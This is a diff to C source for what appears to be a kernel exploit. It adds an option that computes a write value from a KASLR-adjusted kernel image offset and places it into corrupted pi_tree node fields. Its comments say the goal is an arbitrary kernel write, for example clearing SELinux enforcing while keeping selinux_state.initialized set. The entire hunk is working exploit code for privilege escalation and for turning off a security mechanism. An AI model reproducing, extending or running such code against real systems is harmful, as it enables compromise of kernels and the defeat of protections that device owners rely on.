@@ -191,8 +191,19 @@ int sendmsg_carrier_once(int seq, int *out_errno) {
        * the value, so the kernel does *(target) = value.  The value must be
        * a writable kernel address because the erase also stores pc at it. */
       const char *vaddr = getenv("STACK_VALUE_ADDR");
-      uintptr_t val = (vaddr && *vaddr)
-                          ? (uintptr_t)strtoull(vaddr, NULL, 0) : 0;
+      const char *voff = getenv("STACK_VALUE_OFF");
+      uintptr_t val;
+      if (voff && *voff) {
+        /* Value given as an image offset, so it tracks the KASLR slide.
+         * Useful when the value has to satisfy a byte pattern at the
+         * target, e.g. leaving selinux_state.initialized non-zero while
+         * clearing enforcing. */
+        val = text_addr(KIMAGE_TEXT_BASE +
+                        (uintptr_t)strtoull(voff, NULL, 0));
+      } else {
+        val = (vaddr && *vaddr)
+                  ? (uintptr_t)strtoull(vaddr, NULL, 0) : 0;
+      }
       put64(name, 0x48, pselect_custom_target - 8); /* w0 pi_tree parent */
       put64(name, 0x50, val);                       /* w0 pi_tree rb_right */
       put64(name, 0x58, 0);                         /* w0 pi_tree rb_left */
